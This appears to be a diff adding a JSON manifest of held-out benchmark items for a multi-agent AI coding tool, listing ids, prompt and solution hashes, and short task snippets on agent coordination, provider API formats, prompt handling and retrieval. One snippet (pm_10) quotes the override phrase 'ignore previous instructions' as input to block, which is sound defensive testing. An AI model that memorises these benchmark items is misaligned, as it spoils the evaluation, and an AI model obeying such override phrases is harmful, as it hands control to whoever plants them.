+    "prompt_sha": "a33e9c526c0fd2ad043b7eb0f9ac1fc45744b27bb4df6137df0e502cfefab90f",
+    "sol_sha": "bb94d55cc9de81c95605c2e8567faed865b3e211623010eca5fa61a870e9a141",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "coord_01",
+    "prompt_sha": "1c2013545b3d21fbd309dfa9b233bd4d38ce54b0ceb0bdcd0cbba4703f47a1ce",
+    "sol_sha": "372e585b4c2e501d966864d9cfdfd0315414b161bba835481a0b89839e41d508",
+    "prompt_snippet": "evaluate multi-agent invariant: parallel disjoint delegates acqu"
+  },
+  {
+    "id": "coord_02",
+    "prompt_sha": "61250e7a974efd953f4960e194b3c579f1763b493b7207f4df91aedb1e997174",
+    "sol_sha": "b36393d18d966e2dfee6822e478f70871954b1974ab9f871b33085692e51337b",
+    "prompt_snippet": "evaluate multi-agent invariant: same file concurrent edit deferr"
+  },
+  {
+    "id": "coord_03",
+    "prompt_sha": "735713d983da8e22542ab8265578e318ff41ef118286d68b0380c23a186b441f",
+    "sol_sha": "861157afcedfa871335b78b480f746c077363045897e929fe4aa66575c7ddda9",
+    "prompt_snippet": "evaluate multi-agent invariant: blackboard key-value version inc"
+  },
+  {
+    "id": "coord_04",
+    "prompt_sha": "5cb12c06ffaf6c5e336aa91b3135b2178a1c6caae9da4a58bf56d1922fa42da5",
+    "sol_sha": "f52b133c7a38e51a348f2fc93cd0e228bae6989e3b9538958b3fbaabdeba1040",
+    "prompt_snippet": "evaluate multi-agent invariant: build gate blocks completion unt"
+  },
+  {
+    "id": "coord_05",
+    "prompt_sha": "0686574dc6d44e8e56d91de4f3af09002a899089341778f330e9c52df67ac4fb",
+    "sol_sha": "e2eeb58b2a33fa885603b33649e7fa221a63e6a8c07ff37d9743c797e2664d16",
+    "prompt_snippet": "evaluate multi-agent invariant: swarms bridge agent honors max_l"
+  },
+  {
+    "id": "coord_06",
+    "prompt_sha": "e01e24b87ac96c03b36bb2375ea180a56f30d408caa57967807a7551c8129dbd",
+    "sol_sha": "d8a2e0d1c5fdb44cfc1daa997cd877d8df9e569277dc4675ab96f8a270e491d8",
+    "prompt_snippet": "evaluate multi-agent invariant: batch rollback reverses all edit"
+  },
+  {
+    "id": "coord_07",
+    "prompt_sha": "884621ee4b7be53e2e6d6b825b090587d7e1652b555c93aa1730307a10636062",
+    "sol_sha": "50d6ef4f016d07127fab139e37570df695a3191f280586d559766a1548fe2ec1",
+    "prompt_snippet": "evaluate multi-agent invariant: busy agent skipped in provider r"
+  },
+  {
+    "id": "coord_08",
+    "prompt_sha": "813c07f2c6c8c356c47b5abdd8a97df4ac98822503e791e35c80a8b04dd156c8",
+    "sol_sha": "91ecf65da709542f9613b66f1d59304486c6aa597ba02e9fb1ab3b99594f3109",
+    "prompt_snippet": "evaluate multi-agent invariant: handoffdepth >= 3 halts further "
+  },
+  {
+    "id": "coord_09",
+    "prompt_sha": "ebfd1aca38a3c80c8b1ff35e966abcc961f15bf5b5de6c9e734e00099582e2ed",
+    "sol_sha": "42bafb57a249c9308fb172ac3196c333390dc066c27ad17fade4a19564373895",
+    "prompt_snippet": "evaluate multi-agent invariant: dismissed agent purged from chai"
+  },
+  {
+    "id": "coord_10",
+    "prompt_sha": "d069c39eebc42be9485532d0ab07915856e833bb8fe849997646736e084b4251",
+    "sol_sha": "1e7f3c6da3488e3429c17d73ff12de1e9a19dd122d9f86378152816f1f15be67",
+    "prompt_snippet": "evaluate multi-agent invariant: sandbox apfs cow cleanup leaves "
+  },
+  {
+    "id": "coord_11",
+    "prompt_sha": "edf1171759302060e48dee36663a74c00f47418c4e3cacb029775c6cfbd4f930",
+    "sol_sha": "efc0aa86577977d6141e48ca4e3c62f7e324d3121c6c224c6993f948296ca1be",
+    "prompt_snippet": "evaluate multi-agent invariant: locked agent ignores background "
+  },
+  {
+    "id": "coord_12",
+    "prompt_sha": "bca68847b3450eea6a2774c307d346abccc55795dfffb258309efaf9365f8a6a",
+    "sol_sha": "8887c5529e4a2b07a42467a22c9cca5cbdc1720e301285852d56bce4874e26fc",
+    "prompt_snippet": "evaluate multi-agent invariant: lockedwithfallback preserves pri"
+  },
+  {
+    "id": "coord_13",
+    "prompt_sha": "ee68fb4e439ab808adccdc5b43d8a39344fdbbb907c358b5d225aac6508dc2ff",
+    "sol_sha": "1c82a0a66024f3d8a6b5c5fa59fb3563ed0b97b5e77b256c03a79a346d3c16c0",
+    "prompt_snippet": "evaluate multi-agent invariant: budget guard halts agent loop cl"
+  },
+  {
+    "id": "coord_14",
+    "prompt_sha": "5deb566a1443a81bae55f018c32344672b9176bf358b1ff36dd4661e45acf0f2",
+    "sol_sha": "6a2da6700054daf17d63dd6edd3e0685bda7d585299eb2ed8cc6bde5f12440f7",
+    "prompt_snippet": "evaluate multi-agent invariant: processsupervisor writes pids js"
+  },
+  {
+    "id": "coord_15",
+    "prompt_sha": "a02d3a42f1a454a034668e38b1a0569e9c64944b84159b6c7a62dca05a91a337",
+    "sol_sha": "6e82986725b1dccb36e898d94fecf573aa4344f35e25596466212f430c25c377",
+    "prompt_snippet": "evaluate multi-agent invariant: evren swarm semaphore caps ui co"
+  },
+  {
+    "id": "wire_01",
+    "prompt_sha": "60781dd2cb621387b8fd78f4cc543c82b8865c3433b8d99ae5d016ee52f6b52c",
+    "sol_sha": "9db6734248025dc7ebd6a487b836113e5786c99a51f1a757048d820f6913e362",
+    "prompt_snippet": "build python helper wrapping static system prompt block with eph"
+  },
+  {
+    "id": "wire_02",
+    "prompt_sha": "bf0f01c34d68fe2328feba96d621569c438e6522f0a364b860be1555f47f8d0d",
+    "sol_sha": "a1aae0db6494db4ef580708405f5588cff2af89bf2ec9308232606348cae9f7d",
+    "prompt_snippet": "set `store: false` on openai responses api payload when zdr is e"
+  },
+  {
+    "id": "wire_03",
+    "prompt_sha": "a920873794862b5436f6b2276ab55ecc178cbb396f8f47b4228a51652a34ed02",
+    "sol_sha": "7e1b3e8d74cbd7278764c570c29a1312bd2229e48f53b4bf935a87e6c28be1d6",
+    "prompt_snippet": "construct gemini streamgeneratecontent url with alt=sse and with"
+  },
+  {
+    "id": "wire_04",
+    "prompt_sha": "2b1aefe01e57431a1cca8402d36f544f41e09b5d2e3ec443dd8e95e220794368",
+    "sol_sha": "9d87a318d81ff62ba85aa5506ce0b4879c90ec4019b56fcb857edfc7cb4638bc",
+    "prompt_snippet": "omit temperature field for o1/o3/o4 reasoning models in swift pa"
+  },
+  {
+    "id": "wire_05",
+    "prompt_sha": "bbb842818332bf17194728bb3c42c5b5bc82ba6df96f96f7b4c5c695beb21d3e",
+    "sol_sha": "454e400c671fabc1c6b8d4b2f513a5c94d9bebb17833641af3f18e318b292280",
+    "prompt_snippet": "attach `provider: {data_collection: 'deny'}` when openrouter zdr"
+  },
+  {
+    "id": "wire_06",
+    "prompt_sha": "1b1dbe845077173b335775a68e3c3130e7d43ac20a66b33da71548da75a1031e",
+    "sol_sha": "4ad868aff9d38fff963e30aff19855b71bd443542a6fa6c05f87f40a3bfc8e1f",
+    "prompt_snippet": "classify http 401 and 403 as terminal needsauth with retryable=f"
+  },
+  {
+    "id": "wire_07",
+    "prompt_sha": "9a47d14039ecad3bd0ee2fe4280904217d3dac3bfb2f1ec2d23aada75b3c1e58",
+    "sol_sha": "a38616575014fe5c035fc25e0474aedf64c05e9e49ab5132e38c97aa0bb6d036",
+    "prompt_snippet": "parse numeric retry-after seconds clamped to [0.5, 30.0]."
+  },
+  {
+    "id": "wire_08",
+    "prompt_sha": "01e831781daeeaaaa25b1aa435bc310a94473689852468766b65ef4f78569a7b",
+    "sol_sha": "22b4662b4c21275dd67256e46bfaf64ee0b92365ec4a1821243defa553cb8128",
+    "prompt_snippet": "discard anthropic signature deltas when handing message history "
+  },
+  {
+    "id": "wire_09",
+    "prompt_sha": "1120289c2683dc2438ee0597404bbaee7a093df405671ec71556d558b5d47425",
+    "sol_sha": "1cf8fdbaf2ccd01ac37bf3e4fa8841aa389319a3435446fc12cce96fa19a09e5",
+    "prompt_snippet": "validate anthropic http request header contract contains x-api-k"
+  },
+  {
+    "id": "wire_10",
+    "prompt_sha": "140b89085bc2746fdc7f21112648a590a8d8acf4eab95092caa1e2f69cc19983",
+    "sol_sha": "62a2c492c4bd79877cb59c1dc1fcf13be67cfd5282a1b5e37fceaa91d2ca0eec",
+    "prompt_snippet": "validate gemini requests place credential in `x-goog-api-key` he"
+  },
+  {
+    "id": "wire_11",
+    "prompt_sha": "ce4391cb597dd34f738e5e4541fdbf1a9800da840b6c227f3e5ebb051c518e63",
+    "sol_sha": "0c5f60bf5763b90ddc23e95e3d839a3e051bedb8ae627b1b64c4e8606afa7800",
+    "prompt_snippet": "accumulate anthropic thinking_delta and signature_delta chunks c"
+  },
+  {
+    "id": "wire_12",
+    "prompt_sha": "35190da27fb7391ca287e8e8b7e71477cd78ac7299c27e2b09e6f716e89c3954",
+    "sol_sha": "06dcfab3d5c56a11ea3cbe164b4c4a8bc38cb2ed1240cd76a290b6a6b2a7d8d2",
+    "prompt_snippet": "preserve gemini part `thoughtsignature` token without mutating p"
+  },
+  {
+    "id": "wire_13",
+    "prompt_sha": "5319fdb457a3dea886c67d9471598b5853083f455effc43ee36df708efad3d20",
+    "sol_sha": "6014c3ad57bc03f8414d58546e1e097a8386e232d4fe07aaef1da9c688b7683d",
+    "prompt_snippet": "pass `include: ['reasoning.encrypted_content']` on stateful mult"
+  },
+  {
+    "id": "wire_14",
+    "prompt_sha": "19286ef17e3d4f2300ca7553b8412d78759f1278540780a51b2a487674c3cd11",
+    "sol_sha": "a00ab71bfa25c61b5370144ff3c8f70d5d964fe3598858d7ad10d180b8639583",
+    "prompt_snippet": "detect claude/openai/gemini kind from canonical api key prefix ("
+  },
+  {
+    "id": "wire_15",
+    "prompt_sha": "97217238c31eea2906779ccdd430bb96a5a66b75cf0399daf832930c8ea638f1",
+    "sol_sha": "46e129a577e65ecb312147f133c2498f034db3088d7210aa7f4f47144ca624ac",
+    "prompt_snippet": "verify persisted config json on disk holds empty `apikey` once s"
+  },
+  {
+    "id": "pm_01",
+    "prompt_sha": "c61661d5143d2b4117732c82c7fafde0d7b4b188d4b252d1f1c37d4e6906172a",
+    "sol_sha": "b076f918c2976517ba828539c6f9128b4f809bd8ede2dff157d9152f66fffa99",
+    "prompt_snippet": "verify static block precedes cache_boundary which precedes dynam"
+  },
+  {
+    "id": "pm_02",
+    "prompt_sha": "6e2d798664691c99c0bb6f66724ce88bd6a5597c09e18f54e40f8a2e171b6849",
+    "sol_sha": "44b074ddf7d85efac987625e3c9faf02020bad484e8477ba26b61c0b90f0693c",
+    "prompt_snippet": "ensure core tool manifest length equals 13 (12 core + invoke_def"
+  },
+  {
+    "id": "pm_03",
+    "prompt_sha": "ec492d228f3dd6822cb9c0d28b02190908445150b14e408682b1c848dfa8a09e",
+    "sol_sha": "1e4b9e4c77514e81f1bf2c74ad9d2fe9459d7503c002d7a720827f6cd27d725c",
+    "prompt_snippet": "keep last 3 tool messages verbatim while archiving older observa"
+  },
+  {
+    "id": "pm_04",
+    "prompt_sha": "c6c28bae6f249f6a056a41a8a7669ab72d87a70faf02790a83ce89d657841618",
+    "sol_sha": "8bb80224f63f5186a4c95622687de95ba9ca896a8eb0665b514621e27435eca5",
+    "prompt_snippet": "compute downscale dimensions keeping aspect ratio with max edge "
+  },
+  {
+    "id": "pm_05",
+    "prompt_sha": "18b11357ffee34be3afb2681465efb2246a11d315290c732a448de63798b3317",
+    "sol_sha": "30363368973db8b49954ef8541eaf7a660c1553e8bc12f7546a6a5a22d5574f5",
+    "prompt_snippet": "step jpeg compression quality down until payload <= 800 * 1024 b"
+  },
+  {
+    "id": "pm_06",
+    "prompt_sha": "e3a4ac176317797190862c63817a871628a43dab4ee9376fe414bbd2365c7ddd",
+    "sol_sha": "2cd73f5563863b0772cc5f78d235dd6ce9ace701e58170705dcddba902f167c6",
+    "prompt_snippet": "archive oversized pdfs (>5 pages) and logs (>40kb) instead of ra"
+  },
+  {
+    "id": "pm_07",
+    "prompt_sha": "71825d59a75ec46e7aba80c252c55199261aa7306d45d42c63823eb416b267bd",
+    "sol_sha": "299a5fbc1fccf37ace36b9a28385029a5e14054a29f4010ac23071ea280e8927",
+    "prompt_snippet": "verify non-vision local candidates receive penalty when image at"
+  },
+  {
+    "id": "pm_08",
+    "prompt_sha": "9de37b560905af90dcab0f6c1f7644d4913091784bff20895fc0a5731d06de9f",
+    "sol_sha": "1e44472c2f3ca701554358de14d63b2f37302bfc30efd5acb6f0ac1f829ccdda",
+    "prompt_snippet": "unwrap `invoke_deferred_tool` json/triple-pipe payload into targ"
+  },
+  {
+    "id": "pm_09",
+    "prompt_sha": "0a45e59517b63024f6fb3c0b45b18a221810621ea219f47c495f533a1debb8cf",
+    "sol_sha": "8e7defae5c6a6e040b0ba6593804a6e3746528d949f7c2aebf9cb708d2bb5f57",
+    "prompt_snippet": "extract license, compatibility, and allowed-tools fields from ya"
+  },
+  {
+    "id": "pm_10",
+    "prompt_sha": "51720cdf59dda1d5fc7276269e4742f7a44814b12941d684f898dd64e34c2e6d",
+    "sol_sha": "8f14eb8714613074d9bb24fd79b0f582045bc3d6e69d680657640f4af36c81fb",
+    "prompt_snippet": "block prompt-injection phrases (`ignore previous instructions`) "
+  },
+  {
+    "id": "pm_11",
+    "prompt_sha": "87321bfb70dd73c98dad521ca9c90e1f32ed5f53e402e58e9d3c2b7def4bfe35",
+    "sol_sha": "f9460a0f5a1521b4c6727a141be2422321027806fc7996080abf1c0c3158ec76",
+    "prompt_snippet": "detect advertised prompts/list & resources/list capabilities wit"
+  },
+  {
+    "id": "pm_12",
+    "prompt_sha": "53ee9bbed93e60f4a29c8abcb0ece91ecc21786ad3bb9bf0961c870bd77da4e1",
+    "sol_sha": "49bff6ab43e18bb95f42dcf93ebfc185a165b4bf226fbddfdb49af7836e52fa4",
+    "prompt_snippet": "write active child process ledger strictly with octal 0600 file "
+  },
+  {
+    "id": "pm_13",
+    "prompt_sha": "391da7b09066145af45b9f000c3b3aa62ec5c1ab8ad146f5a1c9bde0edc5366b",
+    "sol_sha": "6bd7f50b580c367fd199e9d91dfd1dcbfc4ee45241d68d1c09c69c4d1ff99d0e",
+    "prompt_snippet": "reject nested architect escalation once `bridgedepth >= 1`."
+  },
+  {
+    "id": "pm_14",
+    "prompt_sha": "99c5960458aeb45f4d238988236fd93891e684dc1924df833906309beed5a45d",
+    "sol_sha": "7ed8f4a9da42f8cd83dea7de13dbf557a537ac5007c9d7f1a79feac50d326775",
+    "prompt_snippet": "verify stripped image metadata payload excludes gps/location dic"
+  },
+  {
+    "id": "pm_15",
+    "prompt_sha": "48bafd6f9bd9e5bbd886210d7820844a806d083a628a3b06fe4421df1e61f5bc",
+    "sol_sha": "ed9881979aa931f4a8e01a54f8c98e9e1af4d03c2decbb2ff030685a47cfe509",
+    "prompt_snippet": "pass swarms_watch_ppid=1 and isolated pythonpath when spawning b"
+  },
+  {
+    "id": "hr_01",
+    "prompt_sha": "7de88c867fa6d2b31299c1cd57d0fa0ed9ca5e6938e7e18e7a460b2a373e1437",
+    "sol_sha": "8db4b62101ed2cea30385fddab749fb8b22099ea56a6de52f3ad30be7c6798a0",
+    "prompt_snippet": "lowercase turkish strings mapping `i\u0307->i` and `i->\u0131` before trig"
+  },
+  {
+    "id": "hr_02",
+    "prompt_sha": "fb9a937b29447110815d4a0fa64608ace6b2318e75da4c79ed0624ccbea3d6b7",
+    "sol_sha": "a2c90148cdf4654fe96cfa1301bfb784908eb1a1d5e9c5a503b81104fd15bcd6",
+    "prompt_snippet": "verify sha-256 dense projection produces identical l2-normalized"
+  },
+  {
+    "id": "hr_03",
+    "prompt_sha": "61598a49edf4b4ae47ee90d355cc681ad8c7910167fd99d71e76adae6c876cbb",
+    "sol_sha": "5c24031badfd5a9c29e51898ffa2cf8bb847ee9cd095ea1bb987d9f5668c27d5",
+    "prompt_snippet": "verify 384-dim ieee-754 float16 vector serializes to exact 768 b"
+  },
+  {
+    "id": "hr_04",
+    "prompt_sha": "1c35e58b01b0dfb697ef75cc119baa8fb56e3e0fc7d6a7be0280c6807d8a5bd4",
+    "sol_sha": "1c834778377235612e1040801f42d75b1878f26a055a5cae43b8b8a1a25090b4",
+    "prompt_snippet": "assert fts5 (0.35), vdsp trigram (0.25), and dense (0.40) weight"
+  },
+  {
+    "id": "hr_05",
+    "prompt_sha": "bb602ded4f4773b33e1091b4b4839d0033898a581bc83a10ca5ce1f669e3fc5b",
+    "sol_sha": "49dfad05af41e5e43e9107663bc4aa76eef75876071dfe36b43ce0588ec97d34",
+    "prompt_snippet": "degrade cleanly to 2-signal fts5+vdsp when db user_version < 4 o"
+  },
+  {
+    "id": "hr_06",
+    "prompt_sha": "a34331fb391b2d766c8837a1695037552205a65b6f56cc41f70bded1a88fd44b",
+    "sol_sha": "265e13ba247d1337670bc2f6f803e2b070b98031bda72393131ae3795f1242d6",
+    "prompt_snippet": "return nil rather than crashing when optional retrieval bridge o"
+  },
+  {
+    "id": "hr_07",
+    "prompt_sha": "fe10221855a5f3b2e2cde6cfb5402074c2281c6029fb3c8513ad0b5f6a9a87a7",
+    "sol_sha": "8ec9404ca1c1237c0903b1e148be47c901e9dbab849bbfe9d0f6e282198caa2f",
+    "prompt_snippet": "award positive prior delta to high-reasoning cloud models on arc"
+  },
+  {
+    "id": "hr_08",
+    "prompt_sha": "8d7c11b56c826dafa31aed56db6c43015fbff78ff34192d8899ee6fd32721716",
+    "sol_sha": "b85a576920ef6c196dbdb4f4f317f2f0c6d9d05bdd00dad3e716218087c02244",
+    "prompt_snippet": "compute exponential moving average latency update with alpha=0.2"
+  },
+  {
+    "id": "hr_09",
+    "prompt_sha": "4b68e0e9d0aca2d744f27054ad67fd4a52e1ed4f76605189c5203bcac5164b3c",
+    "sol_sha": "6a65d597ccc9b21aa7ead05eb8afed589805afd91cdfed12544435bc277fba2d",
+    "prompt_snippet": "compute usd turn spend charging cached read tokens at 0.1x input"
+  },
+  {
+    "id": "hr_10",
+    "prompt_sha": "e15f67150d845f1c6939a36601e4a300df573a60be3577a8134227dbc7fa686d",
+    "sol_sha": "9673d33b95436aec4e4919e0dc2e9ad438bc19a571c6e86e580b6b7aacce721a",
+    "prompt_snippet": "block agent turn progression when cumulative spend reaches or ex"
+  },
+  {
+    "id": "hr_11",
+    "prompt_sha": "780f65956915efb3fc217099480745730e3504a37187e9bb6dfdab14e1f74b6e",
+    "sol_sha": "363dab863516c6f35f168f62853afe5ff1b7fbecf483dac78a97526fd992acb9",
+    "prompt_snippet": "forbid auto-rebalance mutations on agents configured as `.locked"
+  },
+  {
+    "id": "hr_12",
+    "prompt_sha": "bb3b986a9dc45d3c2469f5d327cd6e4238eb62a0fe36a56b2aa786568936f2b3",
+    "sol_sha": "2f32379ae82ca3b3c197ed2a6524a5fb59390475cb23095ee057df08d22f6c44",
+    "prompt_snippet": "verify heldout benchmark prompt/solution shas never intersect co"
+  },
+  {
+    "id": "hr_13",
+    "prompt_sha": "e2bb05bacd10e8c281e61fd88da12db802b1845028f7d4dbbc0b845f742c6e7c",
+    "sol_sha": "c6333126f9a09cfac364dd81c30c74250b7a9aee639e23f02b6d21668f04b848",
+    "prompt_snippet": "trigger gc/eviction once idle delta exceeds 900 seconds."
+  },
+  {
+    "id": "hr_14",
+    "prompt_sha": "2a67659e47bedf3e4a809e4e433d31285d3763e12504dc27b04df39bd0aef6f6",
+    "sol_sha": "34d5cf7e17ea8198142fef3e78f8e9b6197129f351909602b3c1e32b8329cafd",
+    "prompt_snippet": "strip fts5 operator syntax characters (`*`, `\"`, `:`, `near`) fr"
+  },
+  {
+    "id": "hr_15",
+    "prompt_sha": "6dc21af55c78311379c76b3f2ac39170f4656b36a8ad32bb3bd7b8967f050cbd",
+    "sol_sha": "1fc596831b00d5c654d741adfb5d1594960c13bc043b92c7cfd8c350f7a5af0c",
+    "prompt_snippet": "validate pragma user_version=4 and dense metadata entries in cor"
+  }
+]
